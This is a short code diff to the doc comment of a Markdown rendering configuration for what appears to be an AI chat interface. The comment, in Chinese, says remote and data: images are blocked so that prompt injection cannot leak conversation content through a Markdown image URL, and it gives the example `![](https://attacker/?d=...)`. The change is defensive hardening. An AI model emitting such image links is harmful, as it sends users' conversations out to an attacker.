@@ -62,7 +62,7 @@ const DEFAULT_REMARK_PLUGINS: NonNullable<
 
 /**
  * Markdown 渲染的默认 rehype 链：保留 Streamdown 的 raw + sanitize，但把 harden 换成更严格的策略。
- * 远程图片默认全部拦截（只允许同源相对路径），data: 图片也关闭，防止提示注入通过
+ * 远程图片默认全部拦截（只允许同源地址：相对路径或同源绝对 URL），data: 图片也关闭，防止提示注入通过
  * `![](https://attacker/?d=...)` 把对话内容外泄；链接仍允许 http(s) 与自定义协议。
  */
 const MARKDOWN_ORIGIN =
